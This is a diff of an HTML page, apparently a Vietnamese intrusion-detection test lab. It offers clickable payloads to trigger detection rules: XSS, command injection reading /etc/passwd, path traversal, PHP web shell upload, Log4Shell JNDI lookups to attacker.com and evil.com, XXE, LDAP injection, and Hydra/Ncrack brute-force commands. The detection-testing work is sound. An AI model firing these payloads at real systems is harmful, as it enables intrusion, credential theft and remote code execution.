-                    <span class="payload-pill" onclick="fillInput('xss-event-input', `<body onload=alert('XSS')>`)">body onload</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Input</label>
-                    <input class="form-input" id="xss-event-input" type="text" placeholder="<img src=x onerror=alert('XSS')>">
-                </div>
-                <button class="btn btn-danger" onclick="testXSS('xss-event-input', 'xss-event-output')">🚀 Send Attack</button>
-                <div class="terminal" id="xss-event-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                <!-- Event Handler XSS -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🖱️</span> XSS - Event Handler</div>
+                        <span class="sid-tag critical">SID:1000019</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- javascript: URI -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🔗</span> XSS - javascript: URI</div>
-                    <span class="sid-tag critical">SID:1000020</span>
-                </div>
-                <p class="card-desc">Sử dụng javascript: protocol trong URI để thực thi code.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('xss-uri-input', `javascript:alert(document.domain)`)">javascript:alert()</span>
-                    <span class="payload-pill" onclick="fillInput('xss-uri-input', `javascript:void(document.location='http://evil.com')`)">javascript:redirect</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Input</label>
-                    <input class="form-input" id="xss-uri-input" type="text" placeholder="javascript:alert(document.domain)">
-                </div>
-                <button class="btn btn-danger" onclick="testXSS('xss-uri-input', 'xss-uri-output')">🚀 Send Attack</button>
-                <div class="terminal" id="xss-uri-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <p class="card-desc">Sử dụng event handler HTML (onmouseover, onerror, onload...) để trigger
+                        JavaScript.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-event-input', `<img src=x onerror=alert('XSS')>`)">&lt;img
+                            onerror=alert()&gt;</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-event-input', `<div onmouseover=alert('XSS')>Hover me</div>`)">onmouseover</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-event-input', `<body onload=alert('XSS')>`)">body onload</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ COMMAND INJECTION ============ -->
-        <div class="section" id="section-cmdi">
-            <div class="section-header">
-                <div class="section-icon red">⌨️</div>
-                <div>
-                    <h2 class="section-title">OS Command Injection</h2>
-                    <p class="section-desc">Test các rule phát hiện Command Injection (SID 1000021 - 1000022)</p>
-                </div>
-            </div>
-
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🐧</span> Ping Utility (Command Injection)</div>
-                    <span class="sid-tag critical">SID:1000021 / 1000022</span>
-                </div>
-                <p class="card-desc">Ứng dụng ping nhận input từ user mà không sanitize, cho phép chèn lệnh OS bằng ; | ` vv.</p>
-                <div class="form-label">Payloads mẫu:</div>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1;whoami')">127.0.0.1;whoami</span>
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|id')">127.0.0.1|id</span>
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1;cat /etc/passwd')">cat /etc/passwd</span>
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|dir')">127.0.0.1|dir (Windows)</span>
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|ipconfig')">ipconfig (Windows)</span>
-                    <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|systeminfo')">systeminfo (Windows)</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Host to Ping (GET /api/ping?host=...)</label>
-                    <input class="form-input" id="cmdi-input" type="text" placeholder="127.0.0.1;whoami">
-                </div>
-                <button class="btn btn-danger" onclick="testCmdI('cmdi-input', 'cmdi-output')">🚀 Execute</button>
-                <div class="terminal" id="cmdi-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Command Output</span>
+                    <div class="form-group">
+                        <label class="form-label">Input</label>
+                        <input class="form-input" id="xss-event-input" type="text"
+                            placeholder="<img src=x onerror=alert('XSS')>">
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🔎</span> DNS Lookup (Command Injection)</div>
-                    <span class="sid-tag critical">SID:1000021 / 1000022</span>
-                </div>
-                <p class="card-desc">Tương tự ping, chức năng DNS lookup cũng dính lỗi command injection.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('dns-input', 'google.com|whoami')">google.com|whoami</span>
-                    <span class="payload-pill" onclick="fillInput('dns-input', 'google.com;ls -la')">google.com;ls -la</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Domain (GET /api/dns?domain=...)</label>
-                    <input class="form-input" id="dns-input" type="text" placeholder="google.com|whoami">
-                </div>
-                <button class="btn btn-danger" onclick="testDNS('dns-input', 'dns-output')">🚀 Execute</button>
-                <div class="terminal" id="dns-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">DNS Output</span>
+                    <button class="btn btn-danger" onclick="testXSS('xss-event-input', 'xss-event-output')">🚀 Send
+                        Attack</button>
+                    <div class="terminal" id="xss-event-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
-            </div>
-        </div>
 
-        <!-- ============ PATH TRAVERSAL ============ -->
-        <div class="section" id="section-traversal">
-            <div class="section-header">
-                <div class="section-icon orange">📂</div>
-                <div>
-                    <h2 class="section-title">Directory / Path Traversal</h2>
-                    <p class="section-desc">Test rule phát hiện Directory Traversal (SID 1000012)</p>
-                </div>
-            </div>
-
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">📁</span> File Reader</div>
-                    <span class="sid-tag high">SID:1000012</span>
-                </div>
-                <p class="card-desc">Endpoint đọc file không sanitize đường dẫn, cho phép truy cập file ngoài thư mục cho phép bằng ../</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('traversal-input', '../../../etc/passwd')">../../../etc/passwd</span>
-                    <span class="payload-pill" onclick="fillInput('traversal-input', '..\\..\\..\\windows\\system32\\drivers\\etc\\hosts')">..\\windows\\hosts</span>
-                    <span class="payload-pill" onclick="fillInput('traversal-input', '../server.js')">../server.js</span>
-                    <span class="payload-pill" onclick="fillInput('traversal-input', '../package.json')">../package.json</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Filename (GET /api/file?name=...)</label>
-                    <input class="form-input" id="traversal-input" type="text" placeholder="../../../etc/passwd">
-                </div>
-                <button class="btn btn-danger" onclick="testTraversal('traversal-input', 'traversal-output')">🚀 Read File</button>
-                <div class="terminal" id="traversal-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">File Content</span>
+                <!-- javascript: URI -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🔗</span> XSS - javascript: URI</div>
+                        <span class="sid-tag critical">SID:1000020</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ FILE UPLOAD ============ -->
-        <div class="section" id="section-upload">
-            <div class="section-header">
-                <div class="section-icon orange">📤</div>
-                <div>
-                    <h2 class="section-title">Malicious File Upload</h2>
-                    <p class="section-desc">Test rule phát hiện upload file PHP web shell (SID 1000027)</p>
-                </div>
-            </div>
-
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🐚</span> PHP Web Shell Upload</div>
-                    <span class="sid-tag critical">SID:1000027</span>
-                </div>
-                <p class="card-desc">Server không kiểm tra loại file, cho phép upload bất kỳ file nào kể cả PHP web shell.</p>
-                
-                <div class="form-group">
-                    <label class="form-label">Chọn file để upload</label>
-                    <div class="upload-area" onclick="document.getElementById('file-input').click()">
-                        <div class="icon">📂</div>
-                        <p id="upload-filename">Click để chọn file (thử upload file .php)</p>
+                    <p class="card-desc">Sử dụng javascript: protocol trong URI để thực thi code.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-uri-input', `javascript:alert(document.domain)`)">javascript:alert()</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-uri-input', `javascript:void(document.location='http://evil.com')`)">javascript:redirect</span>
                     </div>
-                    <input type="file" id="file-input" style="display:none" onchange="updateFilename(this)">
-                </div>
-
-                <p class="card-desc" style="margin-top:8px;">Hoặc tạo web shell tự động:</p>
-                <button class="btn btn-danger" onclick="uploadWebShell('upload-output')">🐚 Upload PHP Web Shell</button>
-                <button class="btn btn-secondary" onclick="uploadFile('upload-output')" style="margin-left:8px;">📤 Upload Selected File</button>
-                
-                <div class="terminal" id="upload-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Upload Result</span>
+                    <div class="form-group">
+                        <label class="form-label">Input</label>
+                        <input class="form-input" id="xss-uri-input" type="text"
+                            placeholder="javascript:alert(document.domain)">
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ XXE / LDAP / LOG4SHELL ============ -->
-        <div class="section" id="section-xxe">
-            <div class="section-header">
-                <div class="section-icon red">📄</div>
-                <div>
-                    <h2 class="section-title">XXE / LDAP Injection / Log4Shell</h2>
-                    <p class="section-desc">Test các lỗ hổng injection nâng cao (SID 1000024 - 1000026)</p>
-                </div>
-            </div>
-
-            <!-- Log4Shell -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🪵</span> Log4Shell (CVE-2021-44228)</div>
-                    <span class="sid-tag critical">SID:1000024</span>
-                </div>
-                <p class="card-desc">JNDI injection thông qua input được log bởi Log4j, cho phép Remote Code Execution.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('log4j-input', '${jndi:ldap://attacker.com/exploit}')">${jndi:ldap://attacker.com/exploit}</span>
-                    <span class="payload-pill" onclick="fillInput('log4j-input', '${jndi:rmi://evil.com:1099/payload}')">${jndi:rmi://evil.com}</span>
-                    <span class="payload-pill" onclick="fillInput('log4j-input', '${${lower:j}ndi:${lower:l}dap://bypass.com/a}')">Obfuscated JNDI</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Username (GET /api/log?username=...)</label>
-                    <input class="form-input" id="log4j-input" type="text" placeholder="${jndi:ldap://attacker.com/exploit}">
-                </div>
-                <button class="btn btn-danger" onclick="testLog4Shell('log4j-input', 'log4j-output')">🚀 Send Payload</button>
-                <div class="terminal" id="log4j-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <button class="btn btn-danger" onclick="testXSS('xss-uri-input', 'xss-uri-output')">🚀 Send
+                        Attack</button>
+                    <div class="terminal" id="xss-uri-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
             </div>
 
-            <!-- XXE -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">📋</span> XXE Injection</div>
-                    <span class="sid-tag critical">SID:1000025</span>
+            <!-- ============ COMMAND INJECTION ============ -->
+            <div class="section" id="section-cmdi">
+                <div class="section-header">
+                    <div class="section-icon red">⌨️</div>
+                    <div>
+                        <h2 class="section-title">OS Command Injection</h2>
+                        <p class="section-desc">Test các rule phát hiện Command Injection (SID 1000021 - 1000022)</p>
+                    </div>
                 </div>
-                <p class="card-desc">XML External Entity cho phép đọc file trên server thông qua XML parser.</p>
-                <div class="form-group">
-                    <label class="form-label">XML Payload (POST /api/xml)</label>
-                    <textarea class="form-textarea" id="xxe-input" rows="6">&lt;?xml version="1.0"?&gt;
+
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🐧</span> Ping Utility (Command Injection)</div>
+                        <span class="sid-tag critical">SID:1000021 / 1000022</span>
+                    </div>
+                    <p class="card-desc">Ứng dụng ping nhận input từ user mà không sanitize, cho phép chèn lệnh OS bằng
+                        ; | ` vv.</p>
+                    <div class="form-label">Payloads mẫu:</div>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('cmdi-input', '127.0.0.1;whoami')">127.0.0.1;whoami</span>
+                        <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|id')">127.0.0.1|id</span>
+                        <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1;cat /etc/passwd')">cat
+                            /etc/passwd</span>
+                        <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|dir')">127.0.0.1|dir
+                            (Windows)</span>
+                        <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|ipconfig')">ipconfig
+                            (Windows)</span>
+                        <span class="payload-pill" onclick="fillInput('cmdi-input', '127.0.0.1|systeminfo')">systeminfo
+                            (Windows)</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Host to Ping (GET /api/ping?host=...)</label>
+                        <input class="form-input" id="cmdi-input" type="text" placeholder="127.0.0.1;whoami">
+                    </div>
+                    <button class="btn btn-danger" onclick="testCmdI('cmdi-input', 'cmdi-output')">🚀 Execute</button>
+                    <div class="terminal" id="cmdi-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Command Output</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🔎</span> DNS Lookup (Command Injection)</div>
+                        <span class="sid-tag critical">SID:1000021 / 1000022</span>
+                    </div>
+                    <p class="card-desc">Tương tự ping, chức năng DNS lookup cũng dính lỗi command injection.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('dns-input', 'google.com|whoami')">google.com|whoami</span>
+                        <span class="payload-pill" onclick="fillInput('dns-input', 'google.com;ls -la')">google.com;ls
+                            -la</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Domain (GET /api/dns?domain=...)</label>
+                        <input class="form-input" id="dns-input" type="text" placeholder="google.com|whoami">
+                    </div>
+                    <button class="btn btn-danger" onclick="testDNS('dns-input', 'dns-output')">🚀 Execute</button>
+                    <div class="terminal" id="dns-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">DNS Output</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- ============ PATH TRAVERSAL ============ -->
+            <div class="section" id="section-traversal">
+                <div class="section-header">
+                    <div class="section-icon orange">📂</div>
+                    <div>
+                        <h2 class="section-title">Directory / Path Traversal</h2>
+                        <p class="section-desc">Test rule phát hiện Directory Traversal (SID 1000012)</p>
+                    </div>
+                </div>
+
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">📁</span> File Reader</div>
+                        <span class="sid-tag high">SID:1000012</span>
+                    </div>
+                    <p class="card-desc">Endpoint đọc file không sanitize đường dẫn, cho phép truy cập file ngoài thư
+                        mục cho phép bằng ../</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('traversal-input', '../../../etc/passwd')">../../../etc/passwd</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('traversal-input', '..\\..\\..\\windows\\system32\\drivers\\etc\\hosts')">..\\windows\\hosts</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('traversal-input', '../server.js')">../server.js</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('traversal-input', '../package.json')">../package.json</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Filename (GET /api/file?name=...)</label>
+                        <input class="form-input" id="traversal-input" type="text" placeholder="../../../etc/passwd">
+                    </div>
+                    <button class="btn btn-danger" onclick="testTraversal('traversal-input', 'traversal-output')">🚀
+                        Read File</button>
+                    <div class="terminal" id="traversal-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">File Content</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- ============ FILE UPLOAD ============ -->
+            <div class="section" id="section-upload">
+                <div class="section-header">
+                    <div class="section-icon orange">📤</div>
+                    <div>
+                        <h2 class="section-title">Malicious File Upload</h2>
+                        <p class="section-desc">Test rule phát hiện upload file PHP web shell (SID 1000027)</p>
+                    </div>
+                </div>
+
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🐚</span> PHP Web Shell Upload</div>
+                        <span class="sid-tag critical">SID:1000027</span>
+                    </div>
+                    <p class="card-desc">Server không kiểm tra loại file, cho phép upload bất kỳ file nào kể cả PHP web
+                        shell.</p>
+
+                    <div class="form-group">
+                        <label class="form-label">Chọn file để upload</label>
+                        <div class="upload-area" onclick="document.getElementById('file-input').click()">
+                            <div class="icon">📂</div>
+                            <p id="upload-filename">Click để chọn file (thử upload file .php)</p>
+                        </div>
+                        <input type="file" id="file-input" style="display:none" onchange="updateFilename(this)">
+                    </div>
+
+                    <p class="card-desc" style="margin-top:8px;">Hoặc tạo web shell tự động:</p>
+                    <button class="btn btn-danger" onclick="uploadWebShell('upload-output')">🐚 Upload PHP Web
+                        Shell</button>
+                    <button class="btn btn-secondary" onclick="uploadFile('upload-output')" style="margin-left:8px;">📤
+                        Upload Selected File</button>
+
+                    <div class="terminal" id="upload-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Upload Result</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- ============ XXE / LDAP / LOG4SHELL ============ -->
+            <div class="section" id="section-xxe">
+                <div class="section-header">
+                    <div class="section-icon red">📄</div>
+                    <div>
+                        <h2 class="section-title">XXE / LDAP Injection / Log4Shell</h2>
+                        <p class="section-desc">Test các lỗ hổng injection nâng cao (SID 1000024 - 1000026)</p>
+                    </div>
+                </div>
+
+                <!-- Log4Shell -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🪵</span> Log4Shell (CVE-2021-44228)</div>
+                        <span class="sid-tag critical">SID:1000024</span>
+                    </div>
+                    <p class="card-desc">JNDI injection thông qua input được log bởi Log4j, cho phép Remote Code
+                        Execution.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('log4j-input', '${jndi:ldap://attacker.com/exploit}')">${jndi:ldap://attacker.com/exploit}</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('log4j-input', '${jndi:rmi://evil.com:1099/payload}')">${jndi:rmi://evil.com}</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('log4j-input', '${${lower:j}ndi:${lower:l}dap://bypass.com/a}')">Obfuscated
+                            JNDI</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Username (GET /api/log?username=...)</label>
+                        <input class="form-input" id="log4j-input" type="text"
+                            placeholder="${jndi:ldap://attacker.com/exploit}">
+                    </div>
+                    <button class="btn btn-danger" onclick="testLog4Shell('log4j-input', 'log4j-output')">🚀 Send
+                        Payload</button>
+                    <div class="terminal" id="log4j-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <!-- XXE -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">📋</span> XXE Injection</div>
+                        <span class="sid-tag critical">SID:1000025</span>
+                    </div>
+                    <p class="card-desc">XML External Entity cho phép đọc file trên server thông qua XML parser.</p>
+                    <div class="form-group">
+                        <label class="form-label">XML Payload (POST /api/xml)</label>
+                        <textarea class="form-textarea" id="xxe-input" rows="6">&lt;?xml version="1.0"?&gt;
 &lt;!DOCTYPE foo [
   &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
 ]&gt;
 &lt;data&gt;&amp;xxe;&lt;/data&gt;</textarea>
-                </div>
-                <button class="btn btn-danger" onclick="testXXE('xxe-input', 'xxe-output')">🚀 Send XML</button>
-                <div class="terminal" id="xxe-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- LDAP Injection -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">📒</span> LDAP Injection</div>
-                    <span class="sid-tag critical">SID:1000026</span>
-                </div>
-                <p class="card-desc">Chèn ký tự đặc biệt vào LDAP filter để bypass xác thực hoặc lấy thông tin trái phép.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('ldap-input', '*)(uid=*))(|(uid=*')">*)(uid=*))(|(uid=*</span>
-                    <span class="payload-pill" onclick="fillInput('ldap-input', 'admin)(|(objectClass=*)')">admin)(|(objectClass=*)</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Username (GET /api/ldap?user=...)</label>
-                    <input class="form-input" id="ldap-input" type="text" placeholder="*)(uid=*))(|(uid=*">
-                </div>
-                <button class="btn btn-danger" onclick="testLDAP('ldap-input', 'ldap-output')">🚀 Send Payload</button>
-                <div class="terminal" id="ldap-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <button class="btn btn-danger" onclick="testXXE('xxe-input', 'xxe-output')">🚀 Send XML</button>
+                    <div class="terminal" id="xxe-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
-            </div>
-        </div>
 
-        <!-- ============ BRUTE FORCE ============ -->
-        <div class="section" id="section-bruteforce">
-            <div class="section-header">
-                <div class="section-icon orange">🔑</div>
-                <div>
-                    <h2 class="section-title">Brute Force Attacks</h2>
-                    <p class="section-desc">Test rule phát hiện Brute Force (SID 1000013, 1000029-1000033)</p>
-                </div>
-            </div>
-
-            <!-- Web Login Brute Force -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🌐</span> Web Login Brute Force</div>
-                    <span class="sid-tag high">SID:1000013</span>
-                </div>
-                <p class="card-desc">Gửi nhiều POST request đến /login liên tục. Rule sẽ trigger khi detect &gt;10 request trong 30 giây.</p>
-                <div class="form-row">
-                    <div class="form-group">
-                        <label class="form-label">Username</label>
-                        <input class="form-input" id="bf-user" type="text" value="admin" placeholder="admin">
+                <!-- LDAP Injection -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">📒</span> LDAP Injection</div>
+                        <span class="sid-tag critical">SID:1000026</span>
+                    </div>
+                    <p class="card-desc">Chèn ký tự đặc biệt vào LDAP filter để bypass xác thực hoặc lấy thông tin trái
+                        phép.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('ldap-input', '*)(uid=*))(|(uid=*')">*)(uid=*))(|(uid=*</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('ldap-input', 'admin)(|(objectClass=*)')">admin)(|(objectClass=*)</span>
                     </div>
                     <div class="form-group">
-                        <label class="form-label">Số lần thử</label>
-                        <input class="form-input" id="bf-count" type="number" value="15" min="1" max="100">
+                        <label class="form-label">Username (GET /api/ldap?user=...)</label>
+                        <input class="form-input" id="ldap-input" type="text" placeholder="*)(uid=*))(|(uid=*">
+                    </div>
+                    <button class="btn btn-danger" onclick="testLDAP('ldap-input', 'ldap-output')">🚀 Send
+                        Payload</button>
+                    <div class="terminal" id="ldap-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
                 </div>
-                <button class="btn btn-danger" onclick="testBruteForce()">🔨 Start Brute Force</button>
-                <div class="terminal" id="bf-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Brute Force Progress</span>
+            </div>
+
+            <!-- ============ BRUTE FORCE ============ -->
+            <div class="section" id="section-bruteforce">
+                <div class="section-header">
+                    <div class="section-icon orange">🔑</div>
+                    <div>
+                        <h2 class="section-title">Brute Force Attacks</h2>
+                        <p class="section-desc">Test rule phát hiện Brute Force (SID 1000013, 1000029-1000033)</p>
                     </div>
-                    <div class="terminal-body"></div>
+                </div>
+
+                <!-- Web Login Brute Force -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🌐</span> Web Login Brute Force</div>
+                        <span class="sid-tag high">SID:1000013</span>
+                    </div>
+                    <p class="card-desc">Gửi nhiều POST request đến /login liên tục. Rule sẽ trigger khi detect &gt;10
+                        request trong 30 giây.</p>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label class="form-label">Username</label>
+                            <input class="form-input" id="bf-user" type="text" value="admin" placeholder="admin">
+                        </div>
+                        <div class="form-group">
+                            <label class="form-label">Số lần thử</label>
+                            <input class="form-input" id="bf-count" type="number" value="15" min="1" max="100">
+                        </div>
+                    </div>
+                    <button class="btn btn-danger" onclick="testBruteForce()">🔨 Start Brute Force</button>
+                    <div class="terminal" id="bf-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Brute Force Progress</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <!-- SSH / FTP / Telnet via tool commands -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🖥️</span> SSH / FTP / RDP / Telnet Brute Force
+                        </div>
+                        <span class="sid-tag high">SID:1000029-1000033</span>
+                    </div>
+                    <p class="card-desc">Các rule này detect brute force trên các service mạng. Test bằng công cụ
+                        command-line:</p>
+
+                    <div class="form-label" style="margin-top:12px;">📋 Lệnh test với Hydra:</div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt
+                        ssh://TARGET_IP<span class="copy-hint">Click to copy</span></div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt
+                        ftp://TARGET_IP<span class="copy-hint">Click to copy</span></div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt
+                        rdp://TARGET_IP<span class="copy-hint">Click to copy</span></div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt
+                        telnet://TARGET_IP<span class="copy-hint">Click to copy</span></div>
+
+                    <div class="form-label" style="margin-top:16px;">📋 Lệnh test với Ncrack:</div>
+                    <div class="cmd-box" onclick="copyCmd(this)">ncrack -p 22 --user admin -P passwords.txt
+                        TARGET_IP<span class="copy-hint">Click to copy</span></div>
                 </div>
             </div>
 
-            <!-- SSH / FTP / Telnet via tool commands -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🖥️</span> SSH / FTP / RDP / Telnet Brute Force</div>
-                    <span class="sid-tag high">SID:1000029-1000033</span>
+            <!-- ============ SENSITIVE DATA ============ -->
+            <div class="section" id="section-sensitive">
+                <div class="section-header">
+                    <div class="section-icon purple">💳</div>
+                    <div>
+                        <h2 class="section-title">Sensitive Data Exposure</h2>
+                        <p class="section-desc">Test rule phát hiện dữ liệu nhạy cảm trên HTTP (SID 1000047-1000049)</p>
+                    </div>
                 </div>
-                <p class="card-desc">Các rule này detect brute force trên các service mạng. Test bằng công cụ command-line:</p>
-                
-                <div class="form-label" style="margin-top:12px;">📋 Lệnh test với Hydra:</div>
